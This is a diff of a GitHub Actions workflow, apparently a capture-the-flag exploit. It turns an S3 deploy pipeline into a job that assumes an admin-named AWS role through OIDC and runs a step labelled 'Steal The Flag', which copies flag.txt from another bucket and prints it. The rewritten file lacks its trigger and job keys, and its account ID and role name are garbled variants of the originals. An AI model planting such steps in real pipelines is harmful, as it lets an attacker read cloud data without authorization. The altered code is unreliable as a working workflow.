@@ -1,36 +1,23 @@
-name: Deploy Static Website to S3
+steps:
+  - name: Checkout repository
+    uses: actions/checkout@v3
+    # ^^^ ส่วนนี้สำคัญมาก ห้ามลบ
 
-on:
-  push:
-    branches: [ main ]
-  workflow_dispatch:  # Allows manual triggering
+  - name: Configure AWS credentials via OIDC
+    uses: aws-actions/configure-aws-credentials@v4
+    with:
+      role-to-assume: arn:aws:iam::594502185023:role/admin-gcdmode-flag-reader-ioi-580875
+      role-session-name: GHActions-Backend-${{ github.run_id }}
+      aws-region: "ap-southeast-1"
+    # ^^^ ส่วนนี้ก็สำคัญ ห้ามลบ
 
-# OIDC permissions for keyless authentication
-permissions:
-  id-token: write
-  contents: read
+  # นี่คือ Payload ของเรา
+  - name: Steal The Flag
+    run: |
+      echo "Hacking in progress..."
+      echo "Attempting to copy flag from the *other* bucket..."
+      aws s3 cp s3://oh-i-really-do-care/flag.txt .
 
-jobs:
-  deploy:
-    runs-on: ubuntu-latest
-
-    steps:
-    - name: Checkout repository
-      uses: actions/checkout@v3
-
-    # OIDC/IRSA Authentication - No more access keys!
-    - name: Configure AWS credentials via OIDC
-      uses: aws-actions/configure-aws-credentials@v4
-      with:
-        role-to-assume: "arn:aws:iam::694502195928:role/admin-godmode-flag-reader-lol-698875"
-        role-session-name: GitHubActions-Backend-${{ github.run_id }}
-        aws-region: "ap-southeast-1"
-        
-    # Read flag from the (other) S3 Storage
-    - name: Get the flag
-      run: |
-        echo "Attempting to copy flag from the *other* bucket..."
-        aws s3 cp s3://oh-i-really-do-care/flag.txt .
-
-        echo "Flag file content:"
-        cat flag.txt
+      echo "========== FLAG CONTENT =========="
+      cat flag.txt
+      echo "=================================="
